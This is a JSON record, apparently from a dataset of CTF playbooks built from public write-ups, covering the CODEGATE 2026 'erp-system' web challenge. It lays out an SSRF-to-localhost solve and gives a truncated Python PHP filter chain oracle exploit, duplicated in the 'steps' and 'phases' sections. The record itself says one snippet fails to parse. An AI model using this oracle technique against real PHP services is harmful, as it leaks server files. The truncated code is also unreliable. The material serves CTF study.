@@ -1,0 +1,169 @@
+{
+  "id": "cloudtronusa-codegate2026-writeups-c1c4bf4cbe83",
+  "technique_id": "TECH-48287DC48A640CF6",
+  "name": "web/erp-system",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "ssrf",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "PHP",
+    "Python"
+  ],
+  "description": "The attachment gives three pieces that fit together directly: db/initdb.d/init.sql gives a working low-privilege login app/src/hash.php gives an SSRF plus attacker-controlled outer PHP filter chain app/src/secret.php gives the real secret read, but only from 127.0.0.1 The solve path is: 1. Log in with the seeded user from init.sql. 2. Use hash.php to fetch a public redirector URL. 3. Make that redirector send the request to 127.0.0.1/secret.php. 4. Pass a valid inner filter so secret.php actually reads /secret/secret_. 5. Use the outer filter chain in hash.php as a PFCOE-style oracle. 6. Recover one byte per secret_ file and join them into the flag.",
+  "concept": "The attachment gives three pieces that fit together directly: db/initdb.d/init.sql gives a working low-privilege login app/src/hash.php gives an SSRF plus attacker-controlled outer PHP filter chain app/src/secret.php gives the real secret read, but only from 127.0.0.1 The solve path is: 1. Log in with the seeded user from init.sql. 2. Use hash.php to fetch a public redirector URL. 3. Make that redirector send the request to 127.0.0.1/secret.php. 4. Pass a valid inner filter so secret.php actually reads /secret/secret_. 5. Use the outer filter chain in hash.php as a PFCOE-style oracle. 6. Recover one byte per secret_ file and join them into the flag.",
+  "objective": "Reproduce the documented solution for web/erp-system and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Final Solve",
+    "Final Solve (command 2)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "CloudTronUSA/codegate2026-writeups",
+    "url": "https://github.com/CloudTronUSA/codegate2026-writeups/blob/03a808133c21b217d4b56d02616ff70ae5d966ab/web/erp-system.md",
+    "author": "CloudTronUSA",
+    "license": "not stated",
+    "path": "web/erp-system.md",
+    "commit": "03a808133c21b217d4b56d02616ff70ae5d966ab",
+    "retrieved_at": "2026-11-26T17:26:31.106662+00:00",
+    "content_sha256": "565c56eb12faf231c3154c773851615860a7e012416e28d7a909d0fd1e368aa9",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "0b55b010fac411bd505c634f9c9291eeeb17344e15fb8a8df25c99fd1b877755",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 1,
+      "failed": 1,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 1,
+          "kind": "python",
+          "error": "python: IndentationError: expected an indented block after 'elif' statement on line 118 (<step-1>, line 120)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/CloudTronUSA/codegate2026-writeups/blob/03a808133c21b217d4b56d02616ff70ae5d966ab/web/erp-system.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/CloudTronUSA/codegate2026-writeups/blob/03a808133c21b217d4b56d02616ff70ae5d966ab/web/erp-system.md"
+  ],
+  "source_repository": "CloudTronUSA/codegate2026-writeups",
+  "author": "CloudTronUSA",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T17:26:31.106726+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "web/erp-system",
+      "ssrf",
+      "Unknown"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "final-solve",
+      "phase": "exploitation",
+      "title": "Final Solve",
+      "action": "run:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nimport argparse\nimport base64\nimport sys\nimport time\n\nimport requests\n\nclass BruteforceError(Exception):\n    pass\n\nclass Bruteforcer:\n    # Adapted from Synacktiv's php_filter_chains_oracle_exploit, trimmed for this challenge.\n    BLOW_UP_UTF32 = \"convert.iconv.L1.UCS-4\"\n    BLOW_UP_INFINITY = \"|\".join([BLOW_UP_UTF32] * 15)\n    HEADER = \"convert.base64-encode\"\n    R4 = \"convert.iconv.UCS-4LE.UCS-4\"\n    R2 = \"convert.iconv.CSUNICODE.UCS-2BE\"\n    ROT1 = \"convert.iconv.437.CP930\"\n    BE = \"convert.quoted-printable-encode|convert.iconv..UTF7|convert.base64-decode|convert.base64-encode\"\n    FLIP = \"convert.iconv.CSUNICODE.CSUNICODE|convert.iconv.UCS-4LE.UCS-4|convert.base64-decode|convert.base64-encode\"\n    FLIP_WARNING_FRIENDLY = (\n        \"convert.quoted-printable-encode|convert.quoted-printable-encode|\"\n        \"convert.iconv.L1.utf7|convert.iconv.L1.utf7|convert.iconv.L1.utf7|convert.iconv.L1.utf7|\"\n        \"convert.iconv.CSUNICODE.CSUNICODE|convert.iconv.UCS-4LE.UCS-4|convert.base64-decode|convert.base64-encode\"\n    )\n\n    def __init__(self, offset: int) -> None:\n        self.offset = offset\n\n    def send(self, filters: str) -> bool:\n        raise NotImplementedError\n\n    def get_nth(self, n: int) -> str:\n        out = []\n        chunk = n // 2\n        if chunk % 2 == 1:\n            out.append(self.R4)\n        out.extend([self.FLIP, self.R4] * int(chunk // 2))\n        if (n % 2 == 1) ^ (chunk % 2 == 1):\n            out.append(self.R2)\n        return \"|\".join(out)\n\n    def find_letter(self, prefix: str) -> str:\n        if not self.send(f\"{prefix}|dechunk|{self.BLOW_UP_INFINITY}\"):\n            if not self.send(f\"{prefix}|{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"):\n                for n in range(5):\n                    if self.send(\n                        f\"{prefix}|\"\n                        + f\"{self.ROT1}|{self.BE}|\" * (n + 1)\n                        + f\"{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n                    ):\n                        return \"edcba\"[n]\n                return False\n            elif not self.send(\n                f\"{prefix}|string.tolower|{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                for n in range(5):\n                    if self.send(\n                        f\"{prefix}|string.tolower|\"\n                        + f\"{self.ROT1}|{self.BE}|\" * (n + 1)\n                        + f\"{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n                    ):\n                        return \"EDCBA\"[n]\n                return False\n            elif not self.send(\n                f\"{prefix}|convert.iconv.CSISO5427CYRILLIC.855|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                return \"*\"\n            elif not self.send(\n                f\"{prefix}|convert.iconv.CP1390.CSIBM932|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                return \"f\"\n            elif not self.send(\n                f\"{prefix}|string.tolower|convert.iconv.CP1390.CSIBM932|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                return \"F\"\n            return False\n        elif not self.send(f\"{prefix}|string.rot13|dechunk|{self.BLOW_UP_INFINITY}\"):\n            if not self.send(\n                f\"{prefix}|string.rot13|{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                for n in range(5):\n                    if self.send(\n                        f\"{prefix}|string.rot13|\"\n                        + f\"{self.ROT1}|{self.BE}|\" * (n + 1)\n                        + f\"{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n                    ):\n                        return \"rqpon\"[n]\n                return False\n            elif not self.send(\n                f\"{prefix}|string.rot13|string.tolower|{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                for n in range(5):\n                    if self.send(\n                        f\"{prefix}|string.rot13|string.tolower|\"\n                        + f\"{self.ROT1}|{self.BE}|\" * (n + 1)\n                        + f\"{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n                    ):\n                        return \"RQPON\"[n]\n                return False\n            elif not self.send(\n                f\"{prefix}|string.rot13|convert.iconv.CP1390.CSIBM932|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                return \"s\"\n            elif not self.send(\n                f\"{prefix}|string.rot13|string.tolower|convert.iconv.CP1390.CSIBM932|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                return \"S\"\n            return False\n        elif not self.send(\n            f\"{prefix}|{self.ROT1}|string.rot13|dechunk|{self.BLOW_UP_INFINITY}\"\n        ):\n            if not self.send(\n                f\"{prefix}|convert.iconv.UTF8.IBM1140|string.rot13|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                return \"+\"\n            elif self.send(\n                f\"{prefix}|{self.ROT1}|string.rot13|{self.BE}|{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-solve-command-2",
+      "phase": "exploitation",
+      "title": "Final Solve (command 2)",
+      "action": "run:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 ./solve.py",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "final-solve",
+      "phase": "exploitation",
+      "title": "Final Solve",
+      "action": "run:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nimport argparse\nimport base64\nimport sys\nimport time\n\nimport requests\n\nclass BruteforceError(Exception):\n    pass\n\nclass Bruteforcer:\n    # Adapted from Synacktiv's php_filter_chains_oracle_exploit, trimmed for this challenge.\n    BLOW_UP_UTF32 = \"convert.iconv.L1.UCS-4\"\n    BLOW_UP_INFINITY = \"|\".join([BLOW_UP_UTF32] * 15)\n    HEADER = \"convert.base64-encode\"\n    R4 = \"convert.iconv.UCS-4LE.UCS-4\"\n    R2 = \"convert.iconv.CSUNICODE.UCS-2BE\"\n    ROT1 = \"convert.iconv.437.CP930\"\n    BE = \"convert.quoted-printable-encode|convert.iconv..UTF7|convert.base64-decode|convert.base64-encode\"\n    FLIP = \"convert.iconv.CSUNICODE.CSUNICODE|convert.iconv.UCS-4LE.UCS-4|convert.base64-decode|convert.base64-encode\"\n    FLIP_WARNING_FRIENDLY = (\n        \"convert.quoted-printable-encode|convert.quoted-printable-encode|\"\n        \"convert.iconv.L1.utf7|convert.iconv.L1.utf7|convert.iconv.L1.utf7|convert.iconv.L1.utf7|\"\n        \"convert.iconv.CSUNICODE.CSUNICODE|convert.iconv.UCS-4LE.UCS-4|convert.base64-decode|convert.base64-encode\"\n    )\n\n    def __init__(self, offset: int) -> None:\n        self.offset = offset\n\n    def send(self, filters: str) -> bool:\n        raise NotImplementedError\n\n    def get_nth(self, n: int) -> str:\n        out = []\n        chunk = n // 2\n        if chunk % 2 == 1:\n            out.append(self.R4)\n        out.extend([self.FLIP, self.R4] * int(chunk // 2))\n        if (n % 2 == 1) ^ (chunk % 2 == 1):\n            out.append(self.R2)\n        return \"|\".join(out)\n\n    def find_letter(self, prefix: str) -> str:\n        if not self.send(f\"{prefix}|dechunk|{self.BLOW_UP_INFINITY}\"):\n            if not self.send(f\"{prefix}|{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"):\n                for n in range(5):\n                    if self.send(\n                        f\"{prefix}|\"\n                        + f\"{self.ROT1}|{self.BE}|\" * (n + 1)\n                        + f\"{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n                    ):\n                        return \"edcba\"[n]\n                return False\n            elif not self.send(\n                f\"{prefix}|string.tolower|{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                for n in range(5):\n                    if self.send(\n                        f\"{prefix}|string.tolower|\"\n                        + f\"{self.ROT1}|{self.BE}|\" * (n + 1)\n                        + f\"{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n                    ):\n                        return \"EDCBA\"[n]\n                return False\n            elif not self.send(\n                f\"{prefix}|convert.iconv.CSISO5427CYRILLIC.855|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                return \"*\"\n            elif not self.send(\n                f\"{prefix}|convert.iconv.CP1390.CSIBM932|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                return \"f\"\n            elif not self.send(\n                f\"{prefix}|string.tolower|convert.iconv.CP1390.CSIBM932|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                return \"F\"\n            return False\n        elif not self.send(f\"{prefix}|string.rot13|dechunk|{self.BLOW_UP_INFINITY}\"):\n            if not self.send(\n                f\"{prefix}|string.rot13|{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                for n in range(5):\n                    if self.send(\n                        f\"{prefix}|string.rot13|\"\n                        + f\"{self.ROT1}|{self.BE}|\" * (n + 1)\n                        + f\"{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n                    ):\n                        return \"rqpon\"[n]\n                return False\n            elif not self.send(\n                f\"{prefix}|string.rot13|string.tolower|{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                for n in range(5):\n                    if self.send(\n                        f\"{prefix}|string.rot13|string.tolower|\"\n                        + f\"{self.ROT1}|{self.BE}|\" * (n + 1)\n                        + f\"{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n                    ):\n                        return \"RQPON\"[n]\n                return False\n            elif not self.send(\n                f\"{prefix}|string.rot13|convert.iconv.CP1390.CSIBM932|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                return \"s\"\n            elif not self.send(\n                f\"{prefix}|string.rot13|string.tolower|convert.iconv.CP1390.CSIBM932|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                return \"S\"\n            return False\n        elif not self.send(\n            f\"{prefix}|{self.ROT1}|string.rot13|dechunk|{self.BLOW_UP_INFINITY}\"\n        ):\n            if not self.send(\n                f\"{prefix}|convert.iconv.UTF8.IBM1140|string.rot13|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):\n                return \"+\"\n            elif self.send(\n                f\"{prefix}|{self.ROT1}|string.rot13|{self.BE}|{self.ROT1}|dechunk|{self.BLOW_UP_INFINITY}\"\n            ):",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-solve-command-2",
+      "phase": "exploitation",
+      "title": "Final Solve (command 2)",
+      "action": "run:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 ./solve.py",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "file",
+    "radare2"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T17:26:31.865308+00:00",
+  "updated_at": "2026-11-26T17:26:31.865322+00:00"
+}
